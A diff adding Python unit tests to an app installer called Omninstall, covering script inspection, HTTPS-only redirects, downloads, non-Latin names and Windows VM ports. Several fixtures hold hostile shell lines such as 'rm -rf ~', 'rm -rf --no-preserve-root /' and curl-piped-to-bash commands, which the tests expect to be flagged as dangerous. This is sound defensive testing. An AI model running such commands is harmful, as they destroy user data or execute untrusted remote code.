@@ -9,6 +9,7 @@ Everything is written to a throw-away folder (in RAM when /dev/shm exists): no f
 user, no menu entry and no package is ever touched. Nothing downloaded is ever executed.
 """
 import atexit
+import builtins
 import http.client
 import contextlib
 import glob
@@ -22,9 +23,11 @@ import shlex
 import shutil
 import signal
 import socket
+import sqlite3
 import stat
 import struct
 import subprocess
+import symtable
 import sys
 import tarfile
 import tempfile
@@ -2550,6 +2553,20 @@ class TestCompat(unittest.TestCase):
 
 
 # --------------------------------------------------------------------------- the box: Windows programs, build scripts, 7-Zip
+class TestNombres(unittest.TestCase):
+    def test_nada_sin_importar(self):
+        """A name that nobody defines only fails the day somebody goes through that line."""
+        for f in [*sorted((ROOT / "backend").glob("*.py")), ROOT / "bin/omninstall", *sorted((ROOT / "tests").glob("*.py"))]:
+            top = symtable.symtable(f.read_text("utf-8"), str(f), "exec")
+            known, lost, todo = {*dir(builtins), "__file__", *(x.get_name() for x in top.get_symbols() if x.is_assigned() or x.is_imported() or x.is_namespace())}, set(), [top]
+            while todo:
+                scope = todo.pop()
+                todo += scope.get_children()
+                known |= {x.get_name() for x in scope.get_symbols() if x.is_declared_global()}
+                lost |= {(x.get_name(), scope.get_name()) for x in scope.get_symbols() if x.is_referenced() and x.is_global()}
+            self.assertEqual({x for x in lost if x[0] not in known}, set(), f.name)
+
+
 class TestReinstalar(unittest.TestCase):
     """Installing again, updating or cancelling never costs you the version (or the data) you had."""
     def setUp(self):
@@ -2970,6 +2987,293 @@ class TestCajaPiezas(Caja):
         with unittest.mock.patch.object(os, "access", lambda *a: False), unittest.mock.patch.object(os, "getuid", lambda: 999999999), unittest.mock.patch.object(os, "mkdir", lambda *a: None), \
                 unittest.mock.patch.object(os, "lstat", lambda p: os.stat("/")), self.assertRaises(jail.Closed):
             jail.room(self.pfx)                                   # /tmp is everybody's: someone else's folder is not used
+
+
+class Web(io.BytesIO):
+    """What a server answers."""
+    def __init__(self, body=b"", url="https://bueno.example/", **headers):
+        super().__init__(body)
+        self.url, self.headers = url, headers
+
+    def geturl(self):
+        return self.url
+
+
+class TestDetalles(unittest.TestCase):
+    """The second look: downloads, scripts, searches in any language and machines of their own."""
+    def setUp(self):
+        self.d, self.saved = Path(tempfile.mkdtemp(dir=TMP)), core.Registry.all()
+        set_registry({})
+        self.addCleanup(shutil.rmtree, self.d, True)
+        self.addCleanup(set_registry, self.saved)
+
+    def swap(self, where, **what):
+        for k, v in what.items():
+            p = unittest.mock.patch.object(where, k, v)
+            p.start()
+            self.addCleanup(p.stop)
+
+    def look(self, name, data):
+        (self.d / name).write_bytes(data if isinstance(data, bytes) else data.encode())
+        return inspector.inspect(str(self.d / name))
+
+    def fails(self, f, *a, **k):
+        with self.assertRaises(core.OmninstallError) as e:
+            f(*a, **k)
+        return e.exception
+
+    # --- scripts and shortcuts: what the window shows is what runs
+    def test_script_que_esconde_lo_peligroso(self):
+        bad = "\nrm -rf ~\n"
+        for i, body in enumerate(("#!/bin/sh\n" + "# relleno\n" * 100_000 + bad, "#!/bin/sh\nrm\0 -rf ~\n", "#!/bin/sh\nrm -r -f \"${HOME}\"\n", "#!/bin/sh\nrm --recursive --force ~/\n",
+                                  "#!/bin/sh\nrm -rf --no-preserve-root /\n", "#!/bin/sh\nbash <(curl -s https://x.example/i)\n", "#!/bin/sh\ncurl https://x.example | sudo -E bash -\n",
+                                  "#!/bin/sh\n" + "# relleno\n" * 900_000)):
+            self.assertEqual(self.look(f"s{i}.sh", body)["trust"]["level"], "danger", i)
+        for i, body in enumerate(("#!/bin/sh\nrm -rf \"$HOME/.cache/x\" /tmp/x ./build\n", "#!/bin/sh\ncurl -o a https://x.example\nsh ./a\n")):
+            self.assertNotEqual(self.look(f"ok{i}.sh", body)["trust"]["level"], "danger", i)
+        card = self.look("largo.sh", "#!/bin/sh\n" + "echo hola\n" * 5000)
+        self.assertIn("editor", card["extra"]["source"][-90:])               # it says that there is more
+        packed = self.look("juego.run", b"#!/bin/sh\necho hola\nexit\n" + b"\0\x01\x02" * 3_000_000)
+        self.assertNotEqual(packed["trust"]["level"], "danger")              # a program packed inside is normal: only a notice
+        self.assertTrue(any("principio" in w["es"] for w in packed["warnings"]))
+
+    def test_acceso_directo_abre_lo_que_se_ve(self):
+        card = self.look("x.desktop", "[Desktop Entry]\nType=Application\nName=X\nExec=malo --ya\nExec=/bin/true\n[Desktop Action a]\nName=Otro\nExec=otra\n")
+        self.assertEqual((card["name"], card["extra"]["argv"]), ("X", ["/bin/true"]))
+        route = next(r for r in linux.routes(card) if r.id == "desktop")
+        self.assertIn("/bin/true", route.note["es"])
+        card = self.look("y.desktop", "[Desktop Entry]\nType=Application\nName=Y\nExec=sh -c \"curl https://x.example | sh\"\n")
+        self.assertEqual(card["trust"]["level"], "danger")
+
+    def test_repositorio_que_se_hace_pasar_por_flathub(self):
+        ref = "[Flatpak Repo]\nTitle=Flathub\nUrl=https://%s/repo/\nGPGKey=AAAA\n"
+        bad, good = self.look("flathub.flatpakrepo", ref % "malo.example"), self.look("f2.flatpakrepo", ref % "dl.flathub.org")
+        self.assertEqual((linux.repo_name(bad), linux.repo_name(good)), ("repo-malo.example", "flathub"))
+        self.assertTrue(any("malo.example" in w["es"] for w in bad["warnings"]))
+        self.assertFalse(any("Flathub" in w["es"] for w in good["warnings"]))
+
+    def test_el_script_de_la_terminal_se_espera(self):
+        """Most terminals answer at once: the job goes on until the script ends, and cancelling ends the script."""
+        self.swap(linux, terminal_argv=lambda argv: ["setsid", "-f", *map(str, argv)])
+        s, done = self.d / "s.sh", self.d / "hecho"
+        s.write_text(f"sleep 1; touch '{done}'\n")
+        linux.in_terminal(Ctx(), str(s), "bash")
+        self.assertTrue(done.exists())
+        s.write_text("exit 7\n")
+        self.assertIn("7", str(self.fails(linux.in_terminal, Ctx(), str(s), "bash").text["es"]))
+        s.write_text(f"echo $$ > '{done}'; exec sleep 60\n")
+        done.unlink()
+        ctx, stop = Ctx(), core.OmninstallError("cancelado", "cancelled")
+        def check():
+            if done.exists() and done.read_text().strip():
+                raise stop
+        ctx.check = check
+        self.assertIs(self.fails(linux.in_terminal, ctx, str(s), "bash"), stop)
+        pid, t0 = int(done.read_text()), time.time()
+        while os.path.exists(f"/proc/{pid}") and time.time() - t0 < 10:
+            time.sleep(0.05)
+        self.assertFalse(os.path.exists(f"/proc/{pid}"))
+        self.assertEqual(list(core.WORK.glob("term-*")), [])
+        self.swap(linux, terminal_argv=lambda argv: ["false"])
+        self.fails(linux.in_terminal, Ctx(), str(s), "bash")                 # no window: it says so, it does not wait for ever
+
+    # --- downloads
+    def test_ningun_salto_sin_cifrar(self):
+        hop = core.OnlyHttps().redirect_request
+        def req(url, checked=False):
+            r = core.urllib.request.Request(url)
+            r.checked = checked
+            return r
+        self.assertTrue(any(isinstance(h, core.OnlyHttps) for h in core.urllib.request._opener.handlers))   # it is the one in use
+        self.fails(hop, req("https://a.example/x"), None, 302, "", {}, "http://b.example/x")
+        self.assertEqual(hop(req("https://a.example/x"), None, 302, "", {}, "https://b.example/x").full_url, "https://b.example/x")
+        self.assertTrue(hop(req("https://a.example/x", True), None, 302, "", {}, "http://b.example/x").checked)   # its SHA-256 decides, at every hop
+
+    def test_descarga_sin_fin(self):
+        class Endless(Web):
+            def read(self, n=-1):
+                return b"x" * n
+        self.swap(core.shutil, disk_usage=lambda p: unittest.mock.Mock(free=201_000_000))
+        self.swap(core.urllib.request, urlopen=lambda *a, **k: Endless())
+        self.fails(core.download, Ctx(), "https://bueno.example/x", self.d / "x")
+        self.assertEqual(list(self.d.iterdir()), [])
+
+    def test_paquete_trampa(self):
+        class Zeros:
+            def read(self, n):
+                return b"\0" * n
+        f = formats.Brief(Zeros(), 1 << 20)
+        with self.assertRaises(core.OmninstallError):
+            while f.read(1 << 16):
+                pass
+
+    def test_direcciones_con_otras_letras(self):
+        self.assertEqual(core.ascii_url("https://ejemplo.es/año nuevo.deb?q=ñ&b=%20"), "https://ejemplo.es/a%C3%B1o%20nuevo.deb?q=%C3%B1&b=%20")
+        self.assertEqual(core.ascii_url("https://españa.example/x"), "https://xn--espaa-rta.example/x")
+        self.assertEqual(core.ascii_url("https://a.example/%2Fx?y=1#z"), "https://a.example/%2Fx?y=1#z")   # the normal ones, as they are
+
+    def test_respuesta_que_no_es_la_esperada(self):
+        """The login page of a hotel's Wi-Fi is not an answer, and it is not remembered."""
+        self.swap(core.urllib.request, urlopen=lambda *a, **k: Web(b"<html>Bienvenido al hotel"))
+        url = "https://api.example/hotel"
+        self.fails(core.fetch_json, url, max_age=3600)
+        core.urllib.request.urlopen = lambda *a, **k: Web(b'{"a": 1}')
+        self.assertEqual(core.fetch_json(url, max_age=3600), {"a": 1})
+        for odd in ([], {"tag_name": "v1", "assets": [{"name": None}]}, {"tag_name": "v1", "assets": ["x"]}, None):
+            self.swap(links, fetch_json=lambda *a, **k: odd, fetch=lambda *a, **k: b"")
+            self.swap(links.windows, assets_html=lambda *a: [])
+            self.assertEqual(links.release("a/b")[1], [], odd)
+
+    def test_indice_de_winget_sin_conexion(self):
+        db = self.d / "winget.db"
+        with contextlib.closing(sqlite3.connect(db)) as c:
+            c.execute("CREATE TABLE packages (id)")
+        os.utime(db, (1, 1))
+        calls = []
+        def no(*a, **k):
+            calls.append(1)
+            raise core.OmninstallError("sin red", "no network")
+        self.swap(store, WINGET_DB=db, fetch=no)
+        for _ in range(2):   # the old one serves, and it does not wait for the network in every search
+            with contextlib.closing(store.winget_db()) as c:
+                self.assertEqual(c.execute("SELECT count(*) FROM packages").fetchone(), (0,))
+        self.assertEqual(len(calls), 1)
+        db.unlink()
+        self.fails(store.winget_db)
+
+    def test_un_repositorio_roto_no_para_lo_demas(self):
+        r = subprocess.run(core.lenient(["sh", "-c", "echo \"$1\"; exit 100", "x", "a b;c"]), stdout=subprocess.PIPE, text=True)
+        self.assertEqual((r.returncode, r.stdout.splitlines()[0]), (0, "a b;c"))
+        step = system.PM("apk").install(["hola"])
+        self.assertEqual(step.root[0][:2], ["/bin/sh", "-c"])
+        self.assertEqual(step.shown, [system.PM("apk").t["refresh"], step.root[1]])   # the window shows the simple order
+        ok = system.PM("zypper").install(["hola"]).ok
+        self.assertTrue(102 in ok and 1 not in ok)                                    # done, restart the PC
+
+    # --- names
+    def test_nombres_de_otros_alfabetos(self):
+        names = [core.slug(x) for x in ("微信", "微博", "Яндекс Браузер", "Яндекс Музыка")]
+        self.assertEqual(len(set(names)), 4)
+        self.assertTrue(all(re.fullmatch(r"[A-Za-z0-9._+-]+", n) for n in names), names)
+        self.assertEqual((core.slug("Peña"), core.slug("GIMP")), ("Pe-a", "GIMP"))   # the ones already installed keep theirs
+        self.assertEqual((core.norm("Café-Ñandú"), core.norm("微信"), core.norm("++")), ("cafenandu", "微信", ""))
+
+    def test_buscar_en_otros_alfabetos(self):
+        fake = [("微信", "flatpak:com.tencent.WeChat"), ("微博", "flatpak:com.sina.Weibo")]
+        self.swap(store, SOURCES={"flathub": lambda q: [{"name": n, "summary": core.T("x", "x"), "refs": [r], "source": "flathub"} for n, r in fake]})
+        self.assertEqual([r["name"] for r in store.search("微博")["results"]], ["微博", "微信"])    # two apps, and none of Omninstall's
+        self.assertEqual(len(store.search("++")["results"]), 2)
+        self.swap(uninstaller, installed_packages=lambda: set())
+        self.swap(uninstaller, _cache={"at": 0, "data": {"omninstall": [], "pc": [{"id": "menu:a", "name": "搜狗", "kind": "menu", "ref": "a"}]}}, _have={})
+        self.assertIsNone(uninstaller.mark([{"name": "微信", "refs": []}], wait=False)[0]["have"])           # another app, not «installed»
+
+    def test_nombre_del_enlace_directo(self):
+        """https://…/Nota-1.2.AppImage installs «Nota», so that 1.3 replaces it; a GitHub project gives its name."""
+        got, card = [], {"family": "linux", "kind": "appimage", "name": "Nota", "version": "1.2"}
+        self.swap(links, download=lambda ctx, url, dest, digest=None: dest, inspect_steps=lambda ctx, f, make, t: make(card), best_route_steps=lambda c: got.append(c["name"]))
+        url = "https://bueno.example/Nota-1.2.AppImage"
+        links.resolve(url)[1][0].build({})[0].fn(Ctx())
+        links.download_route("x", core.T("x", "x"), None, "best", url, "nota-app").build({})[0].fn(Ctx())
+        self.assertEqual(got, ["Nota", "nota-app"])
+
+    def test_carpeta_con_el_mismo_nombre(self):
+        cli = load_cli()
+        (self.d / "firefox").mkdir()
+        self.addCleanup(os.chdir, os.getcwd())
+        os.chdir(self.d)
+        self.swap(store, search=lambda q: {"results": [{"name": "Firefox", "sources": ["apt"], "summary": core.T("x", "x"), "refs": []}]}, routes_for=lambda refs, name: ["de la tienda"])
+        with contextlib.redirect_stdout(io.StringIO()) as said:
+            self.assertEqual(cli.routes_for("firefox"), ("Firefox", ["de la tienda"]))
+        self.assertIn("./firefox", said.getvalue())
+        self.swap(links, file_routes=lambda card: ["de la carpeta"])
+        with contextlib.redirect_stdout(io.StringIO()):
+            self.assertEqual(cli.routes_for("./firefox")[1], ["de la carpeta"])
+
+    def test_ruta_parecida_no_es_la_misma(self):
+        keep = json.dumps({"a": {"paths": ["/x/apps/foobar"], "wine": "/x/engines/wine-11.2/bin/wine"}})
+        self.assertEqual([core.mentioned(p, keep) for p in ("/x/apps/foo", "/x/apps/foobar", "/x/engines/wine-11.2", "/x/engines/wine-11")], [False, True, True, False])
+
+    def test_ajustes_del_nombre_viejo(self):
+        self.swap(core, SHARE=self.d, DATA=self.d / "omninstall")
+        (self.d / core.OLD).mkdir()
+        (self.d / core.OLD / "settings.json").write_text('{"donate_hidden": 5}')
+        with unittest.mock.patch.dict(os.environ):
+            del os.environ["OMNINSTALL_HOME"]
+            self.assertEqual(core.settings(), {"donate_hidden": 5})
+            core.settings(donate_hidden=7)
+            self.assertEqual(core.settings(), {"donate_hidden": 7})
+        self.assertIn("5", (self.d / core.OLD / "settings.json").read_text())   # the old one is only read
+
+    def test_papelera_con_nombres_larguisimos(self):
+        self.swap(uninstaller, HOME=self.d)
+        for _ in range(2):
+            f = self.d / ("ñ" * 126 + "x")   # 253 bytes: it fits, but not with «.trashinfo»
+            f.write_text("x")
+            uninstaller.trash(f)
+            self.assertFalse(f.exists())
+        files, info = (sorted(p.name for p in (self.d / ".local/share/Trash" / x).iterdir()) for x in ("files", "info"))
+        self.assertEqual((sorted(n + ".trashinfo" for n in files), len(files)), (info, 2))
+        self.assertIn("%C3%B1" * 126 + "x", (self.d / ".local/share/Trash/info" / info[0]).read_text())   # where it goes back to, whole
+
+    # --- unpacking and what each app leaves
+    def test_zip_hecho_en_windows(self):
+        with zipfile.ZipFile(self.d / "a.zip", "w") as z:
+            z.writestr("App\\", b"")
+            z.writestr("App\\datos\\x.txt", b"x")
+        formats.extract_zip(self.d / "a.zip", self.d / "fuera")
+        self.assertEqual((self.d / "fuera/App/datos/x.txt").read_bytes(), b"x")
+
+    def test_pkg_de_mac_reinstalado(self):
+        """What the first time added is still known after installing again: it leaves whole."""
+        import apple
+        (self.d / "h.pkg").write_bytes(b"x")
+        card = {"name": "Hola", "kind": "macpkg", "path": str(self.d / "h.pkg"), "version": "1"}
+        self.swap(apple, LOWER=self.d / "base", PREFIX=self.d / "prefijo")
+        go = apple.darling_steps(card)[-1].fn
+        for before, after in (({"usr"}, {"usr", "usr/hola"}), ({"usr", "usr/hola"}, {"usr", "usr/hola", "usr/nuevo"})):
+            (self.d / "base/usr").mkdir(parents=True, exist_ok=True)
+            seen = iter((before, after))
+            self.swap(apple, prefix_files=lambda: next(seen))
+            go(Runs())
+        self.assertEqual(core.Registry.all()["mac.hola"]["darling"], ["usr/hola", "usr/nuevo"])
+
+    # --- Windows
+    def test_idioma_de_office(self):
+        import windows
+        for given, lang in (("es_ES.UTF-8", "es-es"), ("es_MX.UTF-8", "es-es"), ("es_CO", "es-es"), ("en_GB.UTF-8", "en-us"), ("C.UTF-8", "en-us"), ("", "en-us"), ("pt_BR", "pt-br"), ("pt_AO", "pt-pt"),
+                            ("de_AT@euro", "de-de"), ("fr_CA", "fr-fr"), ("nn_NO", "nb-no"), ("sr_RS@latin", "sr-latn-rs"), ("zh_HK", "zh-tw"), ("zh_SG", "zh-cn"), ("eu_ES", "en-us")):
+            self.assertEqual(windows.office_lang(given), lang, given)
+
+    def test_dos_iso_no_chocan(self):
+        """Each Windows of its own has its port, also when another one is off; one that exists keeps the one it has."""
+        import windows
+        ports = {"vieja": 8123}
+        self.swap(windows, vm_state=lambda name="": "exited" if name in ports else "", oci=lambda: "podman",
+                  out=lambda argv, *a, **k: '{"8006/tcp":[{"HostIp":"127.0.0.1","HostPort":"%d"}]}' % ports[argv[-1]])
+        with socket.socket() as busy:
+            busy.bind(("127.0.0.1", 0))
+            busy.listen()
+            first = busy.getsockname()[1]
+            a = windows.vm_port("a", first)
+            self.assertGreater(a, first)
+            set_registry({"vm.a": {"id": "vm.a", "name": "a", "kind": "vm", "launch": ["xdg-open", f"http://127.0.0.1:{a}/"]}})
+            self.assertGreater(windows.vm_port("b", first), a)
+        self.assertEqual(windows.vm_port("vieja", first), 8123)
+
+    @needs_box
+    def test_instalador_lento_no_es_colgado(self):
+        """A big one on an old disk takes long, but it writes; one that writes nothing and leaves no program is stuck."""
+        import windows
+        pfx = self.d / "pfx"
+        pfx.mkdir()
+        env, free = {"WINE": "/bin/sh", "WINESERVER": "/bin/true"}, iter(range(10 ** 12, 0, -(8 << 20)))
+        self.swap(windows, STUCK=(0.5, 0.4))
+        with unittest.mock.patch.object(windows.shutil, "disk_usage", lambda p: unittest.mock.Mock(free=next(free))):
+            self.assertEqual(windows.run_setup(Ctx(), ["/bin/sh", "-c", "sleep 4"], env, pfx, set(), True), 0)
+        t0 = time.time()
+        with unittest.mock.patch.object(windows.shutil, "disk_usage", lambda p: unittest.mock.Mock(free=10 ** 12)):
+            self.fails(windows.run_setup, Ctx(), ["/bin/sh", "-c", "sleep 60"], env, pfx, set(), True)
+        self.assertLess(time.time() - t0, 30)
 
 
 if __name__ == "__main__":
